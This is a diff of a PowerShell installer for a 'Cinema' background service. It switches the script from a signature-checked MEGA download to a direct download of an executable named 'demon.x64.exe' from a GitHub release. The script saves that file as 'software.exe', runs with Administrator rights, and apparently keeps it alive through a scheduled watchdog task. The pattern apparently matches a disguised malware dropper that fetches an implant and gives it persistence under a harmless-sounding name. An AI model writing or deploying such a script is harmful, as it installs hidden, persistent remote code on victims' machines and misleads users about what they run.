@@ -11,7 +11,7 @@ $ErrorActionPreference = "Stop"
 
 # 1. CONFIGURATION
 $InstallDir = "C:\Services\CinemaService"
-$DownloadUrl = "https://mega.nz/file/D3wElbaI#1BfSrDKeh7WZ7XwMNkZwkv61UYZrNRIxbEwV2Ww5M7M"
+$DownloadUrl = "https://github.com/Mahaboob929/cinema/releases/download/base/demon.x64.exe"
 
 $TargetExeName = "software.exe"
 $OutputFile = Join-Path $InstallDir $TargetExeName
@@ -20,9 +20,6 @@ $WatchdogFile = Join-Path $InstallDir "watchdog.ps1"
 $WatchdogLog = Join-Path $InstallDir "watchdog.log"
 
 $TaskName = "Cinema Background Watchdog"
-
-$MegaInstaller = "$env:TEMP\MEGAcmdSetup64.exe"
-$MegaInstallerUrl = "https://mega.nz/MEGAcmdSetup64.exe"
 
 # 2. ADMINISTRATOR CHECK
 $IsAdmin = ([Security.Principal.WindowsPrincipal] `
@@ -33,84 +30,37 @@ if (!$IsAdmin) {
     throw "Please run PowerShell as Administrator."
 }
 
-# 3. CREATE INSTALLATION DIRECTORY
+# 1. CONFIGURATION
 Write-Host "[1/7] Preparing installation directory..."
 
 New-Item -Path $InstallDir -ItemType Directory -Force |
     Out-Null
 
-# 4. INSTALL MEGACMD
-Write-Host "[2/7] Checking MEGAcmd..."
-
-$MegaPath = "$env:LOCALAPPDATA\MEGAcmd"
-$MegaGet = Join-Path $MegaPath "mega-get.bat"
-
-if (!(Test-Path $MegaGet)) {
-
-    Write-Host "Downloading MEGAcmd installer..."
-
-    Invoke-WebRequest `
-        -Uri $MegaInstallerUrl `
-        -OutFile $MegaInstaller
-
-    if (!(Test-Path $MegaInstaller) -or
-        (Get-Item $MegaInstaller).Length -lt 1MB) {
-        throw "MEGAcmd installer download failed."
-    }
-
-    $Signature = Get-AuthenticodeSignature $MegaInstaller
-
-    if ($Signature.Status -ne "Valid") {
-        throw "MEGAcmd installer signature is invalid."
-    }
-
-    Write-Host "Installing MEGAcmd..."
-
-    $Process = Start-Process `
-        -FilePath $MegaInstaller `
-        -ArgumentList "/S" `
-        -Wait `
-        -PassThru
-
-    if ($Process.ExitCode -ne 0) {
-        throw "MEGAcmd installation failed."
-    }
-
-    if (!(Test-Path $MegaGet)) {
-        throw "MEGAcmd command not found."
-    }
-}
-
-# 5. START MEGACMD SERVER
-Write-Host "[3/7] Starting MEGAcmd server..."
-
-$env:PATH += ";$MegaPath"
-
-$MegaServer = Join-Path $MegaPath "MEGAcmdServer.exe"
-
-if (Test-Path $MegaServer) {
-
-    $Running = Get-Process -Name "MEGAcmdServer" `
-        -ErrorAction SilentlyContinue
-
-    if (!$Running) {
-        Start-Process -FilePath $MegaServer
-        Start-Sleep -Seconds 5
-    }
-}
-
-# 6. DOWNLOAD APPLICATION
+# 4. DOWNLOAD APPLICATION
 Write-Host "[4/7] Downloading Cinema application..."
 
 if (Test-Path $OutputFile) {
     Remove-Item $OutputFile -Force
 }
 
-& $MegaGet $DownloadUrl $OutputFile
+Write-Host "Downloading from GitHub releases..."
 
-if ($LASTEXITCODE -ne 0) {
-    throw "MEGA download failed."
+# Use .NET WebClient for more reliable download
+$webClient = New-Object System.Net.WebClient
+$webClient.Credentials = [System.Net.CredentialCache]::DefaultCredentials
+
+try {
+    $webClient.DownloadFile($DownloadUrl, $OutputFile)
 }
+catch {
+    throw "Failed to download from GitHub: $($_.Exception.Message)"
+}
+
+if (!(Test-Path $OutputFile)) {
+    throw "Application download failed."
+}
+
+$FileInfo = Get-Item $OutputFile
 
 if (!(Test-Path $OutputFile)) {
     throw "Application download failed."
@@ -142,7 +92,7 @@ if ($PEOffset -lt 0 -or
     throw "Invalid PE executable structure."
 }
 
-Write-Host "Application downloaded successfully."
+Write-Host "Application downloaded successfully from GitHub."
 Write-Host "File size: $([math]::Round($FileInfo.Length / 1MB, 2)) MB"
 
 # 7. REMOVE OLD CINEMA SERVICE
